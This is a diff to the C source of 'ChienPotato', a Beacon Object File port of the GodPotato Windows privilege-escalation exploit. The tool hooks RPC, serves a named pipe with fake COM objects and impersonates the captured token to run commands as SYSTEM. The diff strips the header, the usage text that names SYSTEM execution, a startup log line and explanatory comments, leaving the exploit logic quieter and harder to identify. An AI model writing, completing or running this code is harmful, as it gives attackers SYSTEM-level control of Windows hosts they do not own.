@@ -1,8 +1,3 @@
-/*
- * ChienPotato BOF - Port from https://github.com/BeichenDream/GodPotato
- * All WinAPIs resolved via LoadLibrary/GetProcAddress except those two.
- * Default: "cmd /c whoami"
- */
  #define SECURITY_WIN32
  #define WIN32_LEAN_AND_MEAN
  #include <windows.h>
@@ -228,25 +223,8 @@ static int is_help_token(const char* s, int len)
 
 static void print_usage(void)
 {
-	static char usage[] =
-		"============================================================================================\n"
-		"Use: Chienpotato [token] [-cmd <command>] [-pipe <name>]\n"
-		"Argument       Description\n"
-		"(none)         Run \"cmd /c whoami\" as SYSTEM.\n"
-		"token          Keep compatibility keyword (runs default command as SYSTEM).\n"
-		"-cmd <cmd>     Run a command as SYSTEM in a spawned process.\n"
-		
-		"help,-h,--help,/?  Show this help.\n"
-		"\n"
-		"Examples:\n"
-		"Chienpotato\n"
-		"Chienpotato token\n"
-		"Chienpotato help\n"
-		"Chienpotato -cmd \"cmd /c whoami /priv\"\n"
-		"Chienpotato -cmd \"cmd /c dir\"\n"
-		"Chienpotato -cmd \"cmd /c whoami\" -pipe \"mycustompipe\"\n"
-		"============================================================================================\n";
-	printf("%s", usage);
+
+	printf(" incorrect command args provided");
 }
 
 static void parse_command_and_pipe_text(char* text, int text_len, char** out_cmd, int* out_cmd_len, char** out_pipe, int* out_pipe_len);
@@ -833,7 +811,7 @@ static void restore_rpc(void)
 	 }
  
 	 /* Prefer the impersonation token we just received from the named pipe client.
-		This avoids the much riskier global handle walk in a BOF context. */
+		 */
 	 {
 		 HANDLE thread_token = NULL;
 		 HANDLE primary = NULL;
@@ -1003,7 +981,6 @@ static void restore_rpc(void)
 	 *ppv = NULL;
 	 return (HRESULT)0x80004002; /* E_NOINTERFACE */
  }
- /* Initialized at runtime to avoid BOF relocation issues with static fn-ptr inits */
  typedef struct {
 	 HRESULT (WINAPI *QueryInterface)(IUnknown*, REFIID, void**);
 	 ULONG (WINAPI *AddRef)(IUnknown*);
@@ -1082,7 +1059,6 @@ static void restore_rpc(void)
  static HRESULT WINAPI bufstream_SetSize(IStream* This, ULARGE_INTEGER libNewSize) { return -1; }
  static HRESULT WINAPI bufstream_Write(IStream* This, const void* pv, ULONG cb, ULONG* pcbWritten) { return -1; }
  
- /* Initialized at runtime to avoid BOF relocation issues with static fn-ptr inits */
  static IStreamVtbl bufstream_vtbl;
  
  /* Base64 decode — handles padding, whitespace, and rejects all other non-alphabet chars */
@@ -1519,10 +1495,9 @@ void go(char* args, int length)
 	 int cmd_is_option_only = 0;
 	 HANDLE hPipeThread = NULL;
 	 HANDLE hTriggerThread = NULL;
-	 /* Built char-by-char so the values are embedded as immediates in .text,
-		not copied from .rodata (which some BOF loaders zero out). */
+
 	 char default_cmd[] = {'c','m','d',' ','/',  'c',' ','w','h','o','a','m','i','\0'};
-	 LOGI( "Starting ChienPotato BOF\n");
+	 
 	 if (resolve_apis() != 0) {
 		 printf( "[!] Failed to resolve APIs\n");
 		 return;
@@ -1533,8 +1508,7 @@ void go(char* args, int length)
 	 is_start = 0;
 	 g_malicious_len = 0;
  
-	 /* Initialize vtables at runtime — static fn-ptr initializers require relocations
-		that BOF loaders may not apply to .data, causing crashes */
+
 	 fake_vtbl.QueryInterface = fake_QueryInterface;
 	 fake_vtbl.AddRef         = fake_AddRef;
 	 fake_vtbl.Release        = fake_Release;
@@ -1633,8 +1607,7 @@ void go(char* args, int length)
 		cmd_str = (char*)default_cmd;
 		cmd_len = (int)sizeof(default_cmd) - 1;
 	}
-	 /* Normalize the command bounds regardless of whether it came from
-		BeaconDataExtract or raw inline-execute bytes. */
+	
 	 if (cmd_str && cmd_len > 0) {
 		 while (cmd_len > 0 &&
 				(cmd_str[0] == ' ' || cmd_str[0] == '\t' || cmd_str[0] == '\r' || cmd_str[0] == '\n'))
@@ -1742,8 +1715,7 @@ void go(char* args, int length)
 	 LOGI( "[*] UseProtseqFunction: %p\n", use_protseq_ptr);
 	 LOGI( "[*] UseProtseqFunctionParamCount: %u\n", (unsigned)use_protseq_param_count);
  
-	 /* Install hook BEFORE CoInitializeEx so we catch the UseProtseq call that
-		RPCSS makes when setting up the new apartment's transport. */
+
 	 LOGK( "[*] HookRPC\n");
 	 hook_rpc();
 	 LOGK( "[*] Start PipeServer\n");
